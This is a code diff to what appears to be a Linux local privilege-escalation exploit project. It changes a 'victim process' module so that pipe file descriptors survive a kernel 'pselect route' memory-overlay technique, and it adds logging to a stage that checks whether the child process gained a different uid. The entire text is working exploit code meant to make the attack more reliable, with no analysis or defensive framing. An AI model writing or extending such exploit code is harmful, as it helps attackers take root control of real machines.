@@ -7,9 +7,11 @@
 #include "session/victim_process.hpp"
 
 #include "attack/ops.hpp"
+#include "kernel/constants.hpp"
 #include "support/native_resource.hpp"
 
 #include <array>
+#include <fcntl.h>
 #include <poll.h>
 
 namespace lsprivilege::session::victim {
@@ -31,6 +33,23 @@ namespace lsprivilege::session::victim {
             (void) write(adj.get(), value, sizeof(value) - 1);
         }
         for (;;) pause();
+    }
+
+    /* The pselect route overlays its fd_sets on the fake waiter and dup2()s the
+     * selected low fds.  Keep the parent's victim pipes above that window so a
+     * routed value whose low bits collide with fd 3..8 cannot replace cmd_write
+     * or uid_read. */
+    static void relocate_victim_pipe(support::UniqueFd &fd) {
+        if (!fd.valid()) return;
+        const int32_t floor =
+                static_cast<int32_t>(kernel::PSELECT_ROUTE_NFDS) + 128;
+        const int32_t moved = fcntl(fd.get(), F_DUPFD_CLOEXEC, floor);
+        if (moved < 0) {
+            pr_warning("victim pipe relocation failed fd=%d errno=%d\n",
+                       fd.get(), errno);
+            return;
+        }
+        fd.reset(moved);
     }
 
     static void child_main(VictimContext &p) {
@@ -194,6 +213,10 @@ namespace lsprivilege::session::victim {
         p.task_write.reset();
         p.cmd_read.reset();
         p.uid_write.reset();
+        relocate_victim_pipe(p.cmd_write);
+        relocate_victim_pipe(p.uid_read);
+        pr_info("victim parent pipes cmd=%d uid=%d\n",
+                p.cmd_write.get(), p.uid_read.get());
         p.set_child(child);
         return child;
     }
@@ -220,7 +243,10 @@ namespace lsprivilege::session::victim {
 
     int32_t verify_w2_stage(void *context) {
         auto *stage = static_cast<struct w2_stage_context *>(context);
-        if (write(stage->pipes.cmd_write.get(), "C", 1) != 1) return 0;
+        if (write(stage->pipes.cmd_write.get(), "C", 1) != 1) {
+            pr_warning("child cmd write failed errno=%d\n", errno);
+            return 0;
+        }
 
         uint32_t child_uid = 9999;
         if (read_verify_timeout(stage->pipes.uid_read.get(), &child_uid,
